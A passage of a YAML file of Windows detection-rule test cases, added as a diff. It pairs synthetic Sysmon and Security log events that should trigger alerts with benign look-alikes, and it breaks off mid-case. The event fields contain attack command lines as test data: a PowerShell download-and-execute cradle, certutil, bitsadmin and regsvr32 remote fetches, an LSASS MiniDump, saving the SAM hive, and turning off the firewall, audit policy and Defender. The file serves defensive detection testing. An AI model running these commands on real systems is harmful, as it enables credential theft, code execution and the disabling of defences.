@@ -1,0 +1,746 @@
+# Windows detection test cases. Each positive case (expect) has a benign counterpart
+# (reject) that looks similar but must not alert.
+#
+# Tokens: {{user}} {{host}} {{computer}} {{ip}} {{guid}} are unique per case; {{n}} is the
+# 1-based repetition number. Field names are the event's own Data names.
+cases:
+  # ---------------------------------------------------------------- initial access
+  - id: DET-001-P
+    detection: DET-001
+    description: executable run from the Downloads folder
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Users\{{user}}\Downloads\invoice.exe', CommandLine: '"C:\Users\{{user}}\Downloads\invoice.exe"', ParentImage: 'C:\Windows\explorer.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100101']
+  - id: DET-001-N
+    detection: DET-001
+    description: installed application run from Program Files
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Program Files\7-Zip\7zFM.exe', CommandLine: '"C:\Program Files\7-Zip\7zFM.exe"', ParentImage: 'C:\Windows\explorer.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100101']
+
+  - id: DET-002-P
+    detection: DET-002
+    description: executable saved with an internet Mark-of-the-Web
+    events:
+      - {channel: sysmon, id: 15, data: {Image: 'C:\Program Files\Mozilla Firefox\firefox.exe', TargetFilename: 'C:\Users\{{user}}\Downloads\setup.exe:Zone.Identifier', Contents: '[ZoneTransfer] ZoneId=3 HostUrl=http://files.soclab.test/setup.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100102']
+  - id: DET-002-N
+    detection: DET-002
+    description: text document downloaded from the internet
+    events:
+      - {channel: sysmon, id: 15, data: {Image: 'C:\Program Files\Mozilla Firefox\firefox.exe', TargetFilename: 'C:\Users\{{user}}\Downloads\notes.txt:Zone.Identifier', Contents: '[ZoneTransfer] ZoneId=3', User: 'SOCLAB\{{user}}'}}
+    reject: ['100102']
+
+  - id: DET-003-P
+    detection: DET-003
+    description: Word starts PowerShell
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -Command Get-Date', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', User: 'SOCLAB\{{user}}'}}
+    expect: ['100103']
+  - id: DET-003-N
+    detection: DET-003
+    description: Word starts the print spooler helper
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\splwow64.exe', CommandLine: 'C:\Windows\splwow64.exe 12288', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', User: 'SOCLAB\{{user}}'}}
+    reject: ['100103']
+
+  # ---------------------------------------------------------------- execution
+  - id: DET-005-P
+    detection: DET-005
+    description: PowerShell with -EncodedCommand (harmless Get-Date payload)
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBEAGEAdABlAA==', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}', ProcessGuid: '{{guid}}'}}
+    expect: ['100110']
+  - id: DET-005-N
+    detection: DET-005
+    description: PowerShell with -ExecutionPolicy and a script file
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -ExecutionPolicy RemoteSigned -File C:\Scripts\inventory.ps1', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100110']
+
+  - id: DET-005-P2
+    detection: DET-005
+    description: encoded PowerShell started from a PowerShell prompt (built-in 92057 also matches)
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -e RwBlAHQALQBEAGEAdABlAA==', ParentImage: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', User: 'SOCLAB\{{user}}', ProcessGuid: '{{guid}}'}}
+    expect: ['100110']
+
+  - id: DET-006-P
+    detection: DET-006
+    description: download cradle in a script block
+    events:
+      - {channel: powershell, id: 4104, data: {MessageNumber: '1', MessageTotal: '1', ScriptBlockText: 'IEX (New-Object Net.WebClient).DownloadString(''http://files.soclab.test/a.ps1'')', ScriptBlockId: '{{guid}}', Path: ''}}
+    expect: ['100111']
+  - id: DET-006-N
+    detection: DET-006
+    description: script that downloads a file but does not execute it
+    events:
+      - {channel: powershell, id: 4104, data: {MessageNumber: '1', MessageTotal: '1', ScriptBlockText: 'Invoke-WebRequest -Uri https://updates.soclab.test/report.csv -OutFile C:\Reports\report.csv', ScriptBlockId: '{{guid}}', Path: 'C:\Scripts\fetch-report.ps1'}}
+    reject: ['100111']
+
+  - id: DET-007-P
+    detection: DET-007
+    description: wscript running a script from Temp
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\{{user}}\AppData\Local\Temp\update.vbs"', ParentImage: 'C:\Windows\explorer.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100112']
+  - id: DET-007-N
+    detection: DET-007
+    description: Windows licence script run by cscript
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript.exe //nologo C:\Windows\System32\slmgr.vbs /dli', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100112']
+
+  - id: DET-008-P
+    detection: DET-008
+    description: certutil -urlcache download
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil.exe -urlcache -split -f http://files.soclab.test/x.txt x.txt', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100113']
+  - id: DET-008-P2
+    detection: DET-008
+    description: bitsadmin transfer
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /transfer job1 http://files.soclab.test/x.txt C:\Temp\x.txt', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100114']
+  - id: DET-008-N
+    detection: DET-008
+    description: certutil viewing a certificate store
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil.exe -store My', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100113', '100114']
+
+  - id: DET-009-P
+    detection: DET-009
+    description: regsvr32 loading a remote scriptlet
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s /n /u /i:http://files.soclab.test/t.sct scrobj.dll', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100115']
+  - id: DET-009-P2
+    detection: DET-009
+    description: rundll32 running a DLL from Temp
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Users\{{user}}\AppData\Local\Temp\helper.dll,Start', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100116']
+  - id: DET-009-N
+    detection: DET-009
+    description: normal rundll32 and regsvr32 use
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL intl.cpl', ParentImage: 'C:\Windows\explorer.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s "C:\Program Files\Common Files\vendor\plugin.dll"', ParentImage: 'C:\Windows\System32\msiexec.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100115', '100116']
+
+  - id: DET-010-P
+    detection: DET-010
+    description: IIS worker starts cmd
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c whoami', ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe', User: 'IIS APPPOOL\DefaultAppPool'}}
+    expect: ['100117']
+  - id: DET-010-N
+    detection: DET-010
+    description: IIS worker starts the .NET compiler
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe', CommandLine: 'csc.exe /noconfig', ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe', User: 'IIS APPPOOL\DefaultAppPool'}}
+    reject: ['100117']
+
+  # ---------------------------------------------------------------- persistence
+  # Task XML as Windows writes it into 4698: declaration and the task namespace, whose
+  # "http://" once made rule 100201 match every task (DET-011-N2 is the regression test).
+  - id: DET-011-P
+    detection: DET-011
+    description: scheduled task that launches PowerShell (event 4698)
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x51aa', TaskName: '\Updater', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions Context="Author"><Exec><Command>powershell.exe</Command><Arguments>-File C:\Users\Public\u.ps1</Arguments></Exec></Actions></Task>'}}
+    expect: ['100201']
+  - id: DET-011-P3
+    detection: DET-011
+    description: scheduled task whose only suspicious part is a URL in its arguments
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x51ac', TaskName: '\Sync', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions Context="Author"><Exec><Command>C:\ProgramData\Sync\sync.exe</Command><Arguments>https://files.soclab.test/a</Arguments></Exec></Actions></Task>'}}
+    expect: ['100201']
+  - id: DET-011-P2
+    detection: DET-011
+    description: schtasks creating a task from AppData
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks.exe /create /tn Updater /tr C:\Users\{{user}}\AppData\Roaming\u.exe /sc onlogon', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100202']
+  - id: DET-011-N
+    detection: DET-011
+    description: scheduled task running a vendor updater
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x51ab', TaskName: '\VendorUpdate', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions Context="Author"><Exec><Command>C:\Program Files\Vendor\update.exe</Command></Exec></Actions></Task>'}}
+    reject: ['100201']
+  - id: DET-011-N2
+    detection: DET-011
+    description: Windows registers a per-user COM handler task at logon (shape of the real \SoftLanding\ tasks)
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x51ad', TaskName: '\SoftLanding\S-1-5-21-1-2-3-1001\SoftLandingDeferralTask-{{guid}}', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.6" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Principals><Principal id="Author"><RunLevel>LeastPrivilege</RunLevel><LogonType>InteractiveToken</LogonType></Principal></Principals><Triggers><TimeTrigger><Repetition><Interval>PT15M</Interval></Repetition></TimeTrigger></Triggers><Actions Context="Author"><ComHandler><ClassId>{AF28889E-B0FD-494C-9FB0-D3B058A96B34}</ClassId><Data /></ComHandler></Actions></Task>'}}
+    reject: ['100201']
+
+  - id: DET-012-P
+    detection: DET-012
+    description: Run key pointing into AppData
+    events:
+      - {channel: sysmon, id: 13, data: {EventType: 'SetValue', Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21-1\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Updater', Details: 'C:\Users\{{user}}\AppData\Roaming\updater.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100203']
+  - id: DET-012-N
+    detection: DET-012
+    description: Run key for an application in Program Files
+    events:
+      - {channel: sysmon, id: 13, data: {EventType: 'SetValue', Image: 'C:\Windows\System32\msiexec.exe', TargetObject: 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\SecurityHealth', Details: '%%ProgramFiles%%\Windows Defender\MSASCuiL.exe', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['100203']
+
+  - id: DET-012-P2
+    detection: DET-012
+    description: Run key starting a VBS script (built-in 92301 also matches)
+    events:
+      - {channel: sysmon, id: 13, data: {EventType: 'SetValue', Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21-1\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce\Sync', Details: 'wscript.exe C:\Users\{{user}}\AppData\Local\Temp\sync.vbs', User: 'SOCLAB\{{user}}'}}
+    expect: ['100203']
+
+  - id: DET-013-P
+    detection: DET-013
+    description: script dropped into the Startup folder
+    events:
+      - {channel: sysmon, id: 11, data: {Image: 'C:\Windows\System32\cmd.exe', TargetFilename: 'C:\Users\{{user}}\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\run.vbs', User: 'SOCLAB\{{user}}'}}
+    expect: ['100204']
+  - id: DET-013-N
+    detection: DET-013
+    description: shortcut added to the Start Menu, not to Startup
+    events:
+      - {channel: sysmon, id: 11, data: {Image: 'C:\Windows\System32\msiexec.exe', TargetFilename: 'C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Vendor\App.lnk', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['100204']
+
+  - id: DET-014-P
+    detection: DET-014
+    description: service whose binary path runs cmd
+    events:
+      - {channel: system, id: 7045, data: {ServiceName: 'updsvc', ImagePath: 'cmd.exe /c C:\Users\Public\s.bat', ServiceType: 'user mode service', StartType: 'auto start', AccountName: 'LocalSystem'}}
+    expect: ['100205']
+  - id: DET-014-N
+    detection: DET-014
+    description: vendor service in Program Files
+    events:
+      - {channel: system, id: 7045, data: {ServiceName: 'VendorAgent', ImagePath: '"C:\Program Files\Vendor\agent.exe" --service', ServiceType: 'user mode service', StartType: 'auto start', AccountName: 'LocalSystem'}}
+    reject: ['100205', '100702']
+
+  - id: DET-015-P
+    detection: DET-015
+    description: WMI event consumer created
+    events:
+      - {channel: sysmon, id: 20, data: {EventType: 'WmiConsumerEvent', Operation: 'Created', User: 'SOCLAB\{{user}}', Name: '"SocLabConsumer"', Type: 'Command Line', Destination: '"cmd.exe /c echo test"'}}
+    expect: ['100206']
+  - id: DET-015-N
+    detection: DET-015
+    description: WMI filter deleted
+    events:
+      - {channel: sysmon, id: 19, data: {EventType: 'WmiFilterEvent', Operation: 'Deleted', User: 'SOCLAB\{{user}}', EventNamespace: '"root\\cimv2"', Name: '"SocLabFilter"', Query: '"SELECT * FROM Win32_ProcessStartTrace"'}}
+    reject: ['100206']
+
+  # ---------------------------------------------------------------- accounts
+  - id: DET-016-P
+    detection: DET-016
+    description: user added to Domain Admins
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4728, data: {MemberName: 'CN={{user}},CN=Users,DC=corp,DC=soclab,DC=internal', MemberSid: 'S-1-5-21-1-2-3-1105', TargetUserName: 'Domain Admins', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-jane', SubjectLogonId: '0x61a1'}}
+    expect: ['100301']
+  - id: DET-016-P2
+    detection: DET-016
+    description: Domain Admins change carrying the group SID (built-in 60159 also matches)
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4728, data: {MemberName: 'CN={{user}},CN=Users,DC=corp,DC=soclab,DC=internal', MemberSid: 'S-1-5-21-1-2-3-1106', TargetUserName: 'Domain Admins', TargetDomainName: 'SOCLAB', TargetSid: 'S-1-5-21-1-2-3-512', SubjectUserName: 'adm-jane', SubjectLogonId: '0x61a3'}}
+    expect: ['100301']
+  - id: DET-016-P3
+    detection: DET-016
+    description: member added to the local Administrators group (built-in 60154 also matches)
+    events:
+      - {channel: security, id: 4732, data: {MemberName: '-', MemberSid: 'S-1-5-21-9-9-9-1002', TargetUserName: 'Administrators', TargetDomainName: 'Builtin', TargetSid: 'S-1-5-32-544', SubjectUserName: '{{user}}', SubjectLogonId: '0x61a4'}}
+    expect: ['100301']
+  - id: DET-016-N
+    detection: DET-016
+    description: user added to a distribution-style group
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4728, data: {MemberName: 'CN={{user}},CN=Users,DC=corp,DC=soclab,DC=internal', MemberSid: 'S-1-5-21-1-2-3-1105', TargetUserName: 'Staff Printers', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-jane', SubjectLogonId: '0x61a2'}}
+    reject: ['100301']
+  - id: DET-016-N2
+    detection: DET-016
+    description: member removed from the local Administrators group (4733; built-in 60154 also matches)
+    events:
+      - {channel: security, id: 4733, data: {MemberName: '-', MemberSid: 'S-1-5-21-9-9-9-1002', TargetUserName: 'Administrators', TargetDomainName: 'Builtin', TargetSid: 'S-1-5-32-544', SubjectUserName: '{{user}}', SubjectLogonId: '0x61a5'}}
+    reject: ['100301']
+
+  - id: DET-017-P
+    detection: DET-017
+    description: domain account created on the domain controller
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4720, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', TargetSid: 'S-1-5-21-1-2-3-1201', SubjectUserName: 'adm-jane', SubjectLogonId: '0x62a1', SamAccountName: '{{user}}'}}
+    expect: ['100302']
+  - id: DET-017-P2
+    detection: DET-017
+    description: local account created on a workstation
+    events:
+      - {channel: security, id: 4720, data: {TargetUserName: '{{user}}', TargetDomainName: '{{host}}', TargetSid: 'S-1-5-21-9-9-9-1001', SubjectUserName: 'adm-jane', SubjectLogonId: '0x62a2', SamAccountName: '{{user}}'}}
+    expect: ['100303']
+  - id: DET-017-N
+    detection: DET-017
+    description: existing account enabled (4722, not a new account)
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4722, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-jane', SubjectLogonId: '0x62a3'}}
+    reject: ['100302', '100303']
+
+  - id: DET-018-P
+    detection: DET-018
+    description: account created then added to Domain Admins in one session
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    delay: 1.0
+    events:
+      - {channel: security, id: 4720, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', TargetSid: 'S-1-5-21-1-2-3-1301', SubjectUserName: 'adm-jane', SubjectLogonId: '0x7018', SamAccountName: '{{user}}'}}
+      - {channel: security, id: 4728, data: {MemberName: 'CN={{user}},CN=Users,DC=corp,DC=soclab,DC=internal', MemberSid: 'S-1-5-21-1-2-3-1301', TargetUserName: 'Domain Admins', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-jane', SubjectLogonId: '0x7018'}}
+    expect: ['101001']
+  - id: DET-018-N
+    detection: DET-018
+    description: group change by a different administrator session
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    delay: 1.0
+    events:
+      - {channel: security, id: 4720, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-jane', SubjectLogonId: '0x7019', SamAccountName: '{{user}}'}}
+      - {channel: security, id: 4728, data: {MemberName: 'CN=old.account,CN=Users,DC=corp,DC=soclab,DC=internal', TargetUserName: 'Domain Admins', TargetDomainName: 'SOCLAB', SubjectUserName: 'adm-omar', SubjectLogonId: '0x8020'}}
+    reject: ['101001']
+
+  - id: DET-019-P
+    detection: DET-019
+    description: debug privilege granted to a standard user
+    events:
+      - {channel: security, id: 4672, data: {SubjectUserName: '{{user}}', SubjectDomainName: 'SOCLAB', SubjectLogonId: '0x9019', PrivilegeList: 'SeDebugPrivilege SeChangeNotifyPrivilege'}}
+    expect: ['100304']
+  - id: DET-019-N
+    detection: DET-019
+    description: debug privilege for an administrator account
+    events:
+      - {channel: security, id: 4672, data: {SubjectUserName: 'adm-{{user}}', SubjectDomainName: 'SOCLAB', SubjectLogonId: '0x901a', PrivilegeList: 'SeDebugPrivilege SeChangeNotifyPrivilege'}}
+    reject: ['100304']
+  - id: DET-019-N2
+    detection: DET-019
+    description: the lab management account socadmin logs on over SSH (seen on corp-ws01)
+    events:
+      - {channel: security, id: 4672, data: {SubjectUserName: 'socadmin', SubjectDomainName: 'CORP-WS01', SubjectLogonId: '0x901b', PrivilegeList: 'SeSecurityPrivilege SeTakeOwnershipPrivilege SeLoadDriverPrivilege SeBackupPrivilege SeRestorePrivilege SeDebugPrivilege SeSystemEnvironmentPrivilege SeImpersonatePrivilege SeDelegateSessionUserImpersonatePrivilege'}}
+    reject: ['100304']
+
+  # ---------------------------------------------------------------- defence evasion
+  - id: DET-020-P
+    detection: DET-020
+    description: Security log cleared (event 1102)
+    events:
+      - {channel: eventlog, id: 1102, data: {SubjectUserSid: 'S-1-5-21-1-2-3-500', SubjectUserName: '{{user}}', SubjectDomainName: 'SOCLAB', SubjectLogonId: '0x2000'}}
+    expect: ['100401']
+  - id: DET-020-N
+    detection: DET-020
+    description: log file rotated (event 1105, not a clear)
+    events:
+      - {channel: eventlog, id: 1105, data: {Channel: 'Security', BackupPath: 'C:\Windows\System32\Winevt\Logs\Archive-Security.evtx', SubjectUserName: '{{user}}'}}
+    reject: ['100401']
+
+  - id: DET-021-P
+    detection: DET-021
+    description: audit policy changed (event 4719)
+    events:
+      - {channel: security, id: 4719, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x2101', CategoryId: '%%8274', SubcategoryId: '%%12544', AuditPolicyChanges: '%%8448'}}
+    expect: ['100402']
+  - id: DET-021-P2
+    detection: DET-021
+    description: auditpol clearing all audit policy
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\auditpol.exe', CommandLine: 'auditpol.exe /clear /y', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100403']
+  - id: DET-021-N
+    detection: DET-021
+    description: auditpol reading the policy
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\auditpol.exe', CommandLine: 'auditpol.exe /get /category:*', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100402', '100403']
+
+  - id: DET-022-P
+    detection: DET-022
+    description: Defender real-time protection disabled (event 5001)
+    events:
+      - {channel: defender, id: 5001, data: {Product Name: 'Microsoft Defender Antivirus', Product Version: '4.18'}}
+    expect: ['100404']
+  - id: DET-022-P2
+    detection: DET-022
+    description: Defender exclusion added (event 5007)
+    events:
+      - {channel: defender, id: 5007, data: {Product Name: 'Microsoft Defender Antivirus', Old Value: '', New Value: 'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths\C:\Users\Public = 0x0'}}
+    expect: ['100405']
+  - id: DET-022-P3
+    detection: DET-022
+    description: Add-MpPreference exclusion on a command line
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -Command Add-MpPreference -ExclusionPath C:\Users\Public', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100406']
+  - id: DET-022-N
+    detection: DET-022
+    description: Defender definition update changes a setting
+    events:
+      - {channel: defender, id: 5007, data: {Product Name: 'Microsoft Defender Antivirus', Old Value: '', New Value: 'HKLM\SOFTWARE\Microsoft\Windows Defender\Signature Updates\SignatureCategoryID = 0x1'}}
+    reject: ['100404', '100405', '100406']
+
+  - id: DET-023-P
+    detection: DET-023
+    description: netsh turning the firewall off
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\netsh.exe', CommandLine: 'netsh advfirewall set allprofiles state off', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100407']
+  - id: DET-023-N
+    detection: DET-023
+    description: netsh showing firewall state
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\netsh.exe', CommandLine: 'netsh advfirewall show allprofiles state', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100407']
+
+  - id: DET-024-P
+    detection: DET-024
+    description: Sysmon service stopped (Sysmon event 4)
+    events:
+      - {channel: sysmon, id: 4, data: {State: 'Stopped', Version: '15.31', SchemaVersion: '4.91'}}
+    expect: ['100408']
+  - id: DET-024-P2
+    detection: DET-024
+    description: Sysmon configuration replaced (Sysmon event 16)
+    events:
+      - {channel: sysmon, id: 16, data: {Configuration: 'C:\Users\{{user}}\quiet.xml', ConfigurationFileHash: 'SHA256=0000'}}
+    expect: ['100409']
+  - id: DET-024-N
+    detection: DET-024
+    description: Sysmon service started
+    events:
+      - {channel: sysmon, id: 4, data: {State: 'Started', Version: '15.31', SchemaVersion: '4.91'}}
+    reject: ['100408']
+
+  # ---------------------------------------------------------------- credential access
+  - id: DET-025-P
+    detection: DET-025
+    description: unusual process reading LSASS memory
+    events:
+      - {channel: sysmon, id: 10, data: {SourceImage: 'C:\Users\{{user}}\AppData\Local\Temp\tool.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1010', SourceUser: 'SOCLAB\{{user}}'}}
+    expect: ['100501']
+  - id: DET-025-N
+    detection: DET-025
+    description: Windows component querying LSASS with limited access
+    events:
+      - {channel: sysmon, id: 10, data: {SourceImage: 'C:\Windows\System32\svchost.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1000', SourceUser: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['100501']
+
+  - id: DET-026-P
+    detection: DET-026
+    description: comsvcs MiniDump command line (string only; nothing is dumped)
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 700 C:\Temp\x.dmp full', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100502']
+  - id: DET-026-P2
+    detection: DET-026
+    description: reg save of the SAM hive (string only)
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg.exe save HKLM\SAM C:\Temp\sam.hiv', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100502']
+  - id: DET-026-N
+    detection: DET-026
+    description: reg save of an application key
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg.exe save HKLM\SOFTWARE\Vendor C:\Backup\vendor.hiv', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100502']
+
+  - id: DET-027-P
+    detection: DET-027
+    description: ten failed logons for one account
+    events:
+      - {channel: security, id: 4625, repeat: 10, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+    expect: ['100504']
+  - id: DET-027-N
+    detection: DET-027
+    description: three mistyped passwords
+    events:
+      - {channel: security, id: 4625, repeat: 3, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '2', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+    reject: ['100504', '100505']
+
+  - id: DET-004-P
+    detection: DET-004
+    description: one source failing against eight accounts
+    events:
+      - {channel: security, id: 4625, repeat: 8, data: {TargetUserName: '{{user}}-{{n}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+    expect: ['100505']
+  - id: DET-004-N
+    detection: DET-004
+    description: one account failing from one source (brute force, not spraying)
+    events:
+      - {channel: security, id: 4625, repeat: 7, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+    reject: ['100505']
+
+  - id: DET-028-P
+    detection: DET-028
+    description: successful network logon straight after repeated failures
+    delay: 0.4
+    events:
+      - {channel: security, id: 4625, repeat: 10, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', SubjectUserName: '-'}}
+    expect: ['101002']
+  - id: DET-028-N
+    detection: DET-028
+    description: successful logon with no preceding failures
+    events:
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}'}}
+    reject: ['101002']
+
+  - id: DET-028-P2
+    detection: DET-028
+    description: NTLM logon straight after repeated failures
+    delay: 0.4
+    events:
+      - {channel: security, id: 4625, repeat: 10, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', Status: '0xc000006d', SubStatus: '0xc000006a'}}
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', AuthenticationPackageName: 'NTLM', LogonProcessName: 'NtLmSsp', WorkstationName: 'KALI', SubjectUserName: '-'}}
+    expect: ['101002']
+
+  - id: DET-029-P
+    detection: DET-029
+    description: RC4 service ticket for a user-account service principal
